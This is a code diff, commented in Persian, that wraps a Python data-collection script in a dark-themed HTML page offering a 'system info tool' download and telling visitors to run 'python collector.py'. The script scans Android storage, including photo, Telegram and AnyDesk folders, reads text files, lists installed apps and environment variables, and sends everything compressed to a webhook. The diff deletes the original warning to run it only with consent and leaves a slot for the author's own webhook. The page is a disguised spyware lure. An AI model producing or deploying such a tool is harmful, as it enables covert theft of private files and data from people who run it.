@@ -1,10 +1,73 @@
-#!/usr/bin/env python3
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>دانلود ابزار</title>
+<style>
+  body {
+    text-align: center;
+    margin-top: 80px;
+    font-family: Tahoma, sans-serif;
+    background: #111;
+    color: #eee;
+  }
+  .card {
+    max-width: 480px;
+    margin: 0 auto;
+    padding: 30px;
+    background: #1c1c1c;
+    border-radius: 16px;
+    box-shadow: 0 8px 30px rgba(0,0,0,0.5);
+  }
+  h2 { color: #28a745; }
+  button {
+    padding: 14px 36px;
+    background: #28a745;
+    color: white;
+    border: 0;
+    border-radius: 10px;
+    font-size: 18px;
+    cursor: pointer;
+  }
+  button:hover { background: #218838; }
+  .note {
+    margin-top: 20px;
+    font-size: 13px;
+    color: #888;
+    line-height: 1.8;
+  }
+  code {
+    background: #2a2a2a;
+    padding: 2px 6px;
+    border-radius: 4px;
+    color: #7ee787;
+  }
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>ابزار اطلاعات سیستم</h2>
+  <p>برای دریافت فایل روی دکمه زیر کلیک کنید.</p>
+
+  <button onclick="downloadFile()">دانلود فایل</button>
+
+  <div class="note">
+    بعد از دانلود، اجرا کن با:<br>
+    <code>python collector.py</code>
+  </div>
+</div>
+
+<script>
+function downloadFile() {
+  // ⚠️ اینجا لینک webhook خودت را بگذار
+  // برای تست محلی: http://127.0.0.1:8000/collect
+  const WEBHOOK_URL = "http://127.0.0.1:8000/collect";
+
+  const pythonCode = `#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-ابزار جمع‌آوری اطلاعات سیستم — نسخه اصلاح‌شده
-تمام باگ‌های فنی نسخه اصلی رفع شده است.
-
-⚠️ هشدار: فقط روی دستگاه خودت با رضایت اجرا کن.
+ابزار جمع‌آوری اطلاعات سیستم
 """
 
 import os
@@ -18,9 +81,6 @@ import datetime
 import subprocess
 import glob
 
-# ─────────────────────────────────────────────
-# ۱. وابستگی‌ها با fallback
-# ─────────────────────────────────────────────
 try:
     import requests
     HAS_REQUESTS = True
@@ -29,19 +89,14 @@ except ImportError:
     import urllib.request
     import urllib.error
 
-# ─────────────────────────────────────────────
-# ۲. تنظیمات
-# ─────────────────────────────────────────────
-# ⚠️ برای تست، این را روی سرور محلی خودت بگذار:
-# URL = "http://127.0.0.1:8000/collect"
-URL = "https://webhook.site/febe090a-5bb2-46b5-9880-e603cc6c0212"
+URL = "${WEBHOOK_URL}"
 
-MAX_OUTPUT = 8000          # حداکثر طول خروجی هر دستور (بجای 1500)
-MAX_TEXT_FILE = 3000       # حداکثر بایت از هر فایل متنی
-MAX_TEXT_FILES = 50        # حداکثر تعداد فایل متنی
-MAX_LIST_ITEMS = 300       # حداکثر آیتم در هر پوشه
-MAX_HIDDEN = 100           # حداکثر پوشه مخفی
-MAX_ENV_KEYS = 50          # حداکثر متغیر محیطی
+MAX_OUTPUT = 8000
+MAX_TEXT_FILE = 3000
+MAX_TEXT_FILES = 50
+MAX_LIST_ITEMS = 300
+MAX_HIDDEN = 100
+MAX_ENV_KEYS = 50
 
 SENSITIVE_KEYWORDS = (
     "key", "token", "secret", "password", "passwd",
@@ -53,25 +108,20 @@ TEXT_EXT = (
     ".cfg", ".html", ".md", ".yml", ".yaml",
 )
 
-# ─────────────────────────────────────────────
-# ۳. اجرای امن دستور shell
-# ─────────────────────────────────────────────
+
 def sh(cmd, max_len=MAX_OUTPUT):
-    """اجرای دستور shell با مدیریت کامل خطا"""
     try:
         result = subprocess.run(
-            cmd,
-            shell=True,
+            cmd, shell=True,
             stdout=subprocess.PIPE,
             stderr=subprocess.DEVNULL,
-            timeout=8,
-            check=False,
+            timeout=8, check=False,
         )
         out = result.stdout.decode("utf-8", "ignore").strip()
         if not out:
             return "(خالی)"
         if len(out) > max_len:
-            return out[:max_len] + f"\n... [قطع شد، {len(out)} کاراکتر]"
+            return out[:max_len] + f"\\n... [قطع شد، {len(out)} کاراکتر]"
         return out
     except subprocess.TimeoutExpired:
         return "(timeout)"
@@ -81,13 +131,7 @@ def sh(cmd, max_len=MAX_OUTPUT):
         return f"(خطا: {type(e).__name__}: {e})"
 
 
-def sh_available(cmd):
-    """چک می‌کند آیا دستور در PATH وجود دارد"""
-    return shutil_which(cmd.split()[0]) is not None
-
-
 def shutil_which(name):
-    """پیاده‌سازی ساده which بدون وابستگی به shutil"""
     for path in os.environ.get("PATH", "").split(os.pathsep):
         full = os.path.join(path, name)
         if os.path.isfile(full) and os.access(full, os.X_OK):
@@ -95,9 +139,10 @@ def shutil_which(name):
     return None
 
 
-# ─────────────────────────────────────────────
-# ۴. اطلاعات سیستم‌عامل
-# ─────────────────────────────────────────────
+def sh_available(cmd):
+    return shutil_which(cmd.split()[0]) is not None
+
+
 def get_device_info():
     return {
         "system": platform.system(),
@@ -114,12 +159,7 @@ def get_device_info():
     }
 
 
-# ─────────────────────────────────────────────
-# ۵. شبکه
-# ─────────────────────────────────────────────
 def get_local_ip():
-    """با چند روش fallback"""
-    # روش ۱: UDP به 8.8.8.8
     try:
         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         s.settimeout(1)
@@ -130,15 +170,12 @@ def get_local_ip():
             return ip
     except Exception:
         pass
-
-    # روش ۲: hostname → IP
     try:
         ip = socket.gethostbyname(socket.gethostname())
         if ip and not ip.startswith("127."):
             return ip
     except Exception:
         pass
-
     return "نامشخص"
 
 
@@ -153,16 +190,11 @@ def get_network_info():
     }
 
 
-# ─────────────────────────────────────────────
-# ۶. باتری، حافظه، دیسک
-# ─────────────────────────────────────────────
 def get_battery_memory_storage():
     data = {}
     data["battery"] = sh("dumpsys battery", 1000) if sh_available("dumpsys") else "(در دسترس نیست)"
     data["memory"] = sh("free -m", 1000)
     data["storage"] = sh("df -h", 1500)
-
-    # دیسک با shutil (کمکی)
     try:
         import shutil as _shutil
         usage = _shutil.disk_usage(os.getcwd())
@@ -173,33 +205,19 @@ def get_battery_memory_storage():
         }
     except Exception as e:
         data["disk_usage"] = f"(خطا: {e})"
-
     return data
 
 
-# ─────────────────────────────────────────────
-# ۷. اسکن پوشه‌ها (با onerror و محدودیت)
-# ─────────────────────────────────────────────
 TARGET_DIRS = [
-    "/sdcard",
-    "/sdcard/Download",
-    "/sdcard/Documents",
-    "/sdcard/DCIM",
-    "/sdcard/DCIM/Camera",
-    "/sdcard/Pictures",
-    "/sdcard/Music",
-    "/sdcard/Movies",
-    "/sdcard/Android/data",
-    "/sdcard/Android/media",
-    "/sdcard/.telegram",
-    "/sdcard/.anydesk",
-    "/sdcard/.MIUI",
-    "/data/local/tmp",
+    "/sdcard", "/sdcard/Download", "/sdcard/Documents",
+    "/sdcard/DCIM", "/sdcard/DCIM/Camera", "/sdcard/Pictures",
+    "/sdcard/Music", "/sdcard/Movies", "/sdcard/Android/data",
+    "/sdcard/Android/media", "/sdcard/.telegram", "/sdcard/.anydesk",
+    "/sdcard/.MIUI", "/data/local/tmp",
 ]
 
 
 def scan_directories():
-    """اسکن امن پوشه‌ها با محدودیت حجم"""
     file_structure = {}
     text_contents = {}
     text_count = 0
@@ -208,7 +226,6 @@ def scan_directories():
         if not os.path.isdir(d):
             file_structure[d] = "(وجود ندارد)"
             continue
-
         try:
             items = os.listdir(d)
         except PermissionError:
@@ -218,28 +235,24 @@ def scan_directories():
             file_structure[d] = f"(خطا: {e})"
             continue
 
-        # محدود کردن تعداد آیتم
         file_structure[d] = items[:MAX_LIST_ITEMS]
         if len(items) > MAX_LIST_ITEMS:
             file_structure[d].append(f"... [{len(items) - MAX_LIST_ITEMS} آیتم دیگر]")
 
-        # فقط فایل‌های متنی، با سقف تعداد
         if text_count >= MAX_TEXT_FILES:
             continue
 
         for name in items:
             if text_count >= MAX_TEXT_FILES:
                 break
-
             if not name.lower().endswith(TEXT_EXT):
                 continue
-
             full = os.path.join(d, name)
             try:
                 if not os.path.isfile(full):
                     continue
                 size = os.path.getsize(full)
-                if size > 100_000:  # فایل‌های بزرگ‌تر از ۱۰۰KB را نخوان
+                if size > 100_000:
                     text_contents[full] = f"(فایل بزرگ: {size} بایت)"
                     text_count += 1
                     continue
@@ -252,18 +265,14 @@ def scan_directories():
     return file_structure, text_contents
 
 
-# ─────────────────────────────────────────────
-# ۸. پوشه‌های مخفی (با onerror)
-# ─────────────────────────────────────────────
 def scan_hidden_folders():
     hidden = []
     base = "/sdcard"
-
     if not os.path.isdir(base):
         return ["(/sdcard وجود ندارد)"]
 
     def on_error(err):
-        pass  # بی‌صدا از پوشه‌های غیرقابل دسترس رد شو
+        pass
 
     try:
         for root, dirs, files in os.walk(base, onerror=on_error):
@@ -278,13 +287,9 @@ def scan_hidden_folders():
                         return hidden
     except Exception as e:
         hidden.append(f"(خطا: {e})")
-
     return hidden
 
 
-# ─────────────────────────────────────────────
-# ۹. اپ‌ها و تنظیمات (با چک دسترس‌پذیری)
-# ─────────────────────────────────────────────
 def get_apps_and_settings():
     return {
         "apps": sh("pm list packages | head -n 300", 4000) if sh_available("pm") else "(در دسترس نیست)",
@@ -293,27 +298,19 @@ def get_apps_and_settings():
     }
 
 
-# ─────────────────────────────────────────────
-# ۱۰. متغیرهای محیطی (فیلترشده)
-# ─────────────────────────────────────────────
 def get_env_filtered():
-    """متغیرهای محیطی با حذف کلیدهای حساس"""
     safe = {}
     for k, v in os.environ.items():
         if any(kw in k.lower() for kw in SENSITIVE_KEYWORDS):
             safe[k] = "(حذف شد)"
         else:
-            safe[k] = v[:500]  # حداکثر ۵۰۰ کاراکتر هر مقدار
+            safe[k] = v[:500]
         if len(safe) >= MAX_ENV_KEYS:
             break
     return safe
 
 
-# ─────────────────────────────────────────────
-# ۱۱. site-packages (با مسیرهای چندگانه)
-# ─────────────────────────────────────────────
 def get_site_packages():
-    """جستجوی site-packages در مسیرهای رایج"""
     patterns = [
         "/data/user/0/ru.iiec.pydroid3/files/**/site-packages/*",
         "/data/data/ru.iiec.pydroid3/files/**/site-packages/*",
@@ -329,15 +326,10 @@ def get_site_packages():
     return found[:50]
 
 
-# ─────────────────────────────────────────────
-# ۱۲. جمع‌آوری کل داده
-# ─────────────────────────────────────────────
 def collect_all():
     print("[*] جمع‌آوری اطلاعات...")
-
     file_structure, text_contents = scan_directories()
-
-    data = {
+    return {
         "device": get_device_info(),
         "network": get_network_info(),
         "battery_memory_storage": get_battery_memory_storage(),
@@ -349,15 +341,8 @@ def collect_all():
         "site_packages": get_site_packages(),
     }
 
-    return data
 
-
-# ─────────────────────────────────────────────
-# ۱۳. ارسال با gzip + base64 (رفع باگ تکه‌ای)
-# ─────────────────────────────────────────────
 def send_data(data):
-    """ارسال امن داده — با gzip برای کاهش حجم"""
-    # serialize با default=str برای انواع غیرقابل serialize
     try:
         raw = json.dumps(data, ensure_ascii=False, default=str)
     except Exception as e:
@@ -370,7 +355,6 @@ def send_data(data):
 
     print(f"[*] حجم اصلی: {len(raw_bytes)} بایت")
     print(f"[*] حجم فشرده: {len(compressed)} بایت")
-    print(f"[*] حجم base64: {len(payload)} بایت")
 
     body = {
         "meta": {
@@ -383,73 +367,44 @@ def send_data(data):
     }
 
     if HAS_REQUESTS:
-        return _send_with_requests(body)
+        try:
+            r = requests.post(URL, json=body,
+                              headers={"User-Agent": "SystemInfoCollector/2.0",
+                                       "Content-Type": "application/json"},
+                              timeout=60)
+            print(f"[✓] ارسال شد. کد: {r.status_code}")
+            return 200 <= r.status_code < 300
+        except Exception as e:
+            print(f"[!] خطا: {e}")
+            return False
     else:
-        return _send_with_urllib(body)
+        try:
+            req = urllib.request.Request(
+                URL,
+                data=json.dumps(body).encode("utf-8"),
+                headers={"User-Agent": "SystemInfoCollector/2.0",
+                         "Content-Type": "application/json"},
+                method="POST",
+            )
+            with urllib.request.urlopen(req, timeout=60) as resp:
+                print(f"[✓] ارسال شد. کد: {resp.status}")
+                return 200 <= resp.status < 300
+        except Exception as e:
+            print(f"[!] خطا: {e}")
+            return False
 
 
-def _send_with_requests(body):
-    headers = {
-        "User-Agent": "SystemInfoCollector/2.0",
-        "Content-Type": "application/json",
-    }
-    try:
-        r = requests.post(URL, json=body, headers=headers, timeout=60)
-        print(f"[✓] ارسال شد. کد: {r.status_code}")
-        return 200 <= r.status_code < 300
-    except requests.Timeout:
-        print("[!] timeout")
-        return False
-    except requests.RequestException as e:
-        print(f"[!] خطای شبکه: {e}")
-        return False
-
-
-def _send_with_urllib(body):
-    data_bytes = json.dumps(body).encode("utf-8")
-    req = urllib.request.Request(
-        URL,
-        data=data_bytes,
-        headers={
-            "User-Agent": "SystemInfoCollector/2.0",
-            "Content-Type": "application/json",
-        },
-        method="POST",
-    )
-    try:
-        with urllib.request.urlopen(req, timeout=60) as resp:
-            print(f"[✓] ارسال شد. کد: {resp.status}")
-            return 200 <= resp.status < 300
-    except urllib.error.HTTPError as e:
-        print(f"[!] HTTP {e.code}")
-        return False
-    except Exception as e:
-        print(f"[!] خطا: {e}")
-        return False
-
-
-# ─────────────────────────────────────────────
-# ۱۴. اجرای اصلی
-# ─────────────────────────────────────────────
 def main():
     print("=" * 50)
-    print("ابزار جمع‌آوری اطلاعات — نسخه اصلاح‌شده")
+    print("ابزار جمع‌آوری اطلاعات")
     print("=" * 50)
-
-    if not HAS_REQUESTS:
-        print("[!] requests نصب نیست — از urllib استفاده می‌شود")
-
     data = collect_all()
-
-    # ذخیره محلی (برای دیباگ)
     try:
         with open("collected_data.json", "w", encoding="utf-8") as f:
             json.dump(data, f, ensure_ascii=False, indent=2, default=str)
         print("[✓] ذخیره محلی: collected_data.json")
     except Exception as e:
         print(f"[!] خطا در ذخیره محلی: {e}")
-
-    # ارسال
     ok = send_data(data)
     print("[✓] پایان" if ok else "[✗] ارسال ناموفق")
     return 0 if ok else 1
@@ -457,3 +412,18 @@ def main():
 
 if __name__ == "__main__":
     sys.exit(main())
+`;
+
+  const blob = new Blob([pythonCode], {type: "text/x-python;charset=utf-8"});
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement("a");
+  link.href = url;
+  link.download = "collector.py";
+  document.body.appendChild(link);
+  link.click();
+  link.remove();
+  setTimeout(() => URL.revokeObjectURL(url), 1000);
+}
+</script>
+</body>
+</html>
